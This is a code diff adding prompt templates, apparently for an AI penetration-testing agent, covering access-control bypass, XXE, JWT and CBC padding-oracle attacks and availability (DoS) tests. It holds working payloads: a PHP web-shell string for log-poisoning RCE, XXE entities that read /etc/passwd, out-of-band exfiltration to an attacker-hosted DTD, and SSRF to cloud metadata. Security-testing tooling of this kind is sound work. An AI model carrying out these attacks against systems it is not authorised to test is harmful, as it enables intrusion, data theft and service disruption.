@@ -230,7 +230,7 @@ export const EXPLOITATION_GROUPS: SESubGroup[] = [
       {
         suggestions: [
           { label: 'Test service availability (auto-select best vector)', prompt: 'Perform an availability test against the target. Analyze the discovered services and vulnerabilities from the graph, select the most effective test vector (known CVE, HTTP application, Layer 4 flood, or application logic), execute the test, and verify the service impact.' },
-          { label: 'Test web server resilience', prompt: 'Test the web server resilience on the target. Choose the best approach based on the server type and version — try slowloris, slow POST, known CVE modules, or crafted crash requests. Verify the service impact.' },
+          { label: 'Test web server resilience', prompt: 'Test the web server resilience on the target. Choose the best approach based on the server type and version - try slowloris, slow POST, known CVE modules, or crafted crash requests. Verify the service impact.' },
           { label: 'Stress test target service availability', prompt: 'Test the resilience of the target service to availability disruption. Try multiple test vectors (up to the configured max attempts), document which ones succeed and which fail, and report whether the service is resilient or vulnerable.' },
         ],
       },
@@ -292,6 +292,54 @@ export const EXPLOITATION_GROUPS: SESubGroup[] = [
           { label: 'Log poisoning chain to RCE', prompt: 'Identify a writable web-server log via path traversal (var/log/apache2/access.log or var/log/nginx/access.log). Send a request with a User-Agent of <?php system($_GET[\\\"c\\\"]); ?> via execute_curl, then include the log through the LFI sink with &c=id appended. Capture the command output.' },
           { label: 'Fuzz hidden file parameters with ffuf', prompt: 'Use execute_arjun on the candidate endpoint to surface hidden file/path/template parameters, then run execute_ffuf with the raft-medium-directories wordlist as FUZZ values to enumerate which paths the sink will read. Filter on response size and code.' },
           { label: 'Run Nuclei LFI templates', prompt: 'Run execute_nuclei -u http://TARGET -tags lfi,fileinclusion,traversal -severity critical,high,medium against the target to surface known LFI / path-traversal CVEs and template patterns. Cross-reference findings with the graph.' },
+        ],
+      },
+    ],
+  },
+  {
+    id: 'access_control',
+    title: 'Broken Access Control',
+    items: [
+      {
+        suggestions: [
+          { label: 'Bypass a 401/403 on a restricted path', prompt: 'For the endpoint returning 401/403, capture a baseline (status, length, body hash) with execute_curl, then sweep the bypass matrix against BOTH the directory and the concrete resource behind it: full HTTP method/verb space (standard + WebDAV + randomized-case + a non-standard token), method-override headers (X-HTTP-Method-Override), and path normalization (trailing slash, trailing dot, //, /./, /..;/, %2e, %2f, double-encoding). Report any mutation that returns the protected content.' },
+          { label: 'Trust-header bypass (X-Original-URL etc.)', prompt: 'Test reverse-proxy trust-header bypass on the blocked path. First send X-Original-URL / X-Rewrite-URL pointing at a definitely-invalid path and confirm the back-end returns its OWN 404 (proving it honors the header); then swap to the restricted path. Also sweep X-Forwarded-For, X-Real-IP, X-Custom-IP-Authorization, X-Forwarded-Host, and Referer, diffing each against the baseline.' },
+          { label: 'Hunt IDOR / BOLA with a two-account differential', prompt: 'Map every user-controllable object reference (numeric id, UUID, filename, token) in URLs, params, and JSON bodies. Using two accounts if available, request objects owned by User B while authenticated as User A across read/create/update/delete/export routes and diff responses; a 200 returning data owned by another principal confirms IDOR. Enumerate predictable ids with execute_ffuf (decimal/hex/timestamp) and script the two-session diff with execute_code.' },
+          { label: 'Forced browsing to hidden admin functions', prompt: 'Enumerate privileged/admin endpoints with execute_ffuf against SecLists Discovery/Web-Content wordlists, diffing status/length against a known-denied baseline; mine client JS with execute_jsluice and render with execute_playwright to surface endpoints the UI hides. Then call each privileged function as a low/no-privilege principal and diff to confirm missing function-level authorization.' },
+          { label: 'Tamper client-side role / hidden fields', prompt: 'Run execute_arjun to discover hidden parameters (role, isAdmin, uid, debug), then use execute_curl to flip role/flag/level values in query strings, cookies, hidden form fields, and JSON bodies and diff the response toward privileged access. Test mass assignment by adding fields the API did not send you (role, owner, isVerified) to update/create bodies.' },
+          { label: 'Attack a JWT / session token', prompt: 'Decode the session/JWT with execute_code and inspect role/identity claims. Test alg:none (unsigned, signature stripped, plus mixed-case obfuscation), attempt an offline weak-secret crack with jwt_tool or hashcat mode 16500 via kali_shell, test RS->HS key confusion and kid handling, then forge a privileged claim and diff the authorized response. For plain role cookies, tamper the value directly.' },
+        ],
+      },
+    ],
+  },
+  {
+    id: 'xxe',
+    title: 'XML External Entity (XXE)',
+    items: [
+      {
+        suggestions: [
+          { label: 'Find and probe the XML attack surface', prompt: 'Enumerate every endpoint that parses XML: SOAP / XML-RPC / REST-that-takes-XML, any .wsdl or ?wsdl artifact, and file uploads that accept SVG / DOCX / XLSX / SAML. With execute_curl, POST a minimal well-formed XML document (Content-Type: application/xml) to each candidate and read the response and error text to confirm which endpoint parses XML and which element names it expects. Authenticate first if the endpoint sits behind a login.' },
+          { label: 'Confirm entity processing then read a file (in-band)', prompt: 'On the XML-parsing endpoint, first send a CONTROL internal entity (<!DOCTYPE r [ <!ENTITY probe "MARKER"> ]><r><field>&probe;</field></r>) and diff the response to prove entity substitution is on. Then swap to an external SYSTEM entity pointing at file:///etc/hostname referenced in a reflected field; once proven, enumerate and read the objective file. Build the bodies with execute_code so the & and % characters survive.' },
+          { label: 'Blind XXE: out-of-band exfiltration via external DTD', prompt: 'When nothing is reflected, stand up a listener (interactsh, or python3 -m http.server on kali via job_spawn), then send a client body referencing your external DTD (<!DOCTYPE r SYSTEM "http://YOUR-HOST/oob.dtd">) whose DTD defines a parameter entity that reads file:///etc/passwd and appends it to a callback URL. Read the exfiltrated data from your listener log; wrap the source in php://filter base64 or use an ftp:// callback for multi-line files.' },
+          { label: 'Error-based XXE via a local system DTD (no egress)', prompt: 'If the target cannot reach your callback, use error-based exfiltration through an on-target DTD: reference file:///usr/share/xml/fontconfig/fonts.dtd, redefine a parameter entity to embed file:///etc/passwd into a nonexistent-file path, and read the file contents from the resulting parse-error message. Craft the nested parameter-entity payload with execute_code and send via execute_curl.' },
+          { label: 'Deliver XXE by switching content-type or via XInclude', prompt: 'If the endpoint takes JSON or form data, re-send the request with Content-Type: application/xml and an equivalent XML body carrying the DOCTYPE + external entity. If the DOCTYPE is stripped but you control a value inside server-composed XML, use XInclude instead: <r xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></r>.' },
+          { label: 'XXE via file upload (SVG / OOXML) and SSRF via entities', prompt: 'For an upload that accepts SVG, embed a DOCTYPE with an external entity and reference it in a <text> element (works when the app rasterizes or echoes the SVG). For DOCX/XLSX, unzip with kali_shell (7z x), inject an external-DTD OOB payload into word/document.xml or xl/workbook.xml, rezip and upload. To pivot to SSRF, point the entity at http://169.254.169.254/latest/meta-data/ or an internal service and read the reflected or exfiltrated response.' },
+        ],
+      },
+    ],
+  },
+  {
+    id: 'crypto_attack',
+    title: 'Cryptographic Attacks',
+    items: [
+      {
+        suggestions: [
+          { label: 'Inventory and fingerprint crypto tokens', prompt: 'Enumerate every attacker-controllable value the server decrypts or verifies (session/auth/remember cookies, hidden fields, token/sig/state params, Authorization headers). With execute_code, url-decode then base64/hex-decode each, record the raw byte length, and check whether it changes per issue. Fingerprint the construction: length a multiple of 8/16 (block cipher / CBC with prepended IV), repeating 16-byte blocks (ECB), three dot-separated parts (JWT), a fixed-length trailer (keyed MAC/HMAC), or an n/e/c triple (RSA).' },
+          { label: 'Detect and run a CBC padding oracle', prompt: 'Resend the ciphertext token with single bytes flipped (last byte of the last block, and IV bytes) and classify responses into buckets: padding/format error vs content/authz rejected vs accepted, comparing status, body, length and timing. If the padding-error bucket is distinguishable, script a CBC padding-oracle attack in execute_code (requests loop, no padbuster available) to DECRYPT the token block-by-block, then run it in reverse to FORGE a ciphertext that decrypts to a value that passes the check.' },
+          { label: 'CBC bit-flip / ECB cut-and-paste (no key)', prompt: 'If the token is unauthenticated CBC, use bit-flipping: to change plaintext byte j of block i, XOR byte j of the preceding ciphertext block (or the IV for block 0) by known_pt ^ desired_pt, targeting a block whose corruption the app ignores. If it is ECB, probe by encrypting a long run of one character to find repeated blocks, then cut-and-paste equal-size blocks (or do byte-at-a-time recovery of an appended secret). Script the byte math with execute_code + pwntools.' },
+          { label: 'Attack a JWT (alg:none / confusion / weak secret)', prompt: 'Decode the JWT header and payload. Try alg:none with the signature stripped; if HS*, crack the secret offline with hashcat -m 16500 or jwt_tool -C -d wordlist and re-sign forged claims; if RS256, fetch the public key (/.well-known/jwks.json or a cert endpoint) and forge an HS256 token signed with the public-key bytes as the HMAC secret (algorithm confusion). Also test kid path/injection, jwk, and jku header injection with jwt_tool.' },
+          { label: 'Hash length extension on H(secret||message)', prompt: 'If a signature is MAC = H(secret || message) with a Merkle-Damgard hash (MD5/SHA1/SHA256) rather than HMAC (recognise by digest length), forge a valid MAC for message||padding||appended-data without the secret: brute-force the secret length and script the Merkle-Damgard state-restore in execute_code (hashpump is not installed; pip install hashpumpy if the sandbox has network). The classic sink is a signed URL/query string like ?...&mac=.' },
+          { label: 'Keystream reuse, RSA, and predictable tokens', prompt: 'For stream/CTR/GCM ciphertexts, test nonce/keystream reuse: XOR two ciphertexts from the same key+nonce to cancel the keystream (two-time pad) and crib-drag or recover the keystream from a known plaintext. For RSA n/e/c, try small-e cube root, gcd of two moduli (shared prime), Fermat (close primes), and Wiener (small d) with Crypto.Util.number, querying factordb.com via requests. For generated tokens (session ids, reset tokens, OTPs), collect several samples and test LCG/Mersenne-Twister/time-seed predictability before assuming strong crypto. Always rule out classical ciphers and layered base64/hex/XOR encodings first.' },
         ],
       },
     ],
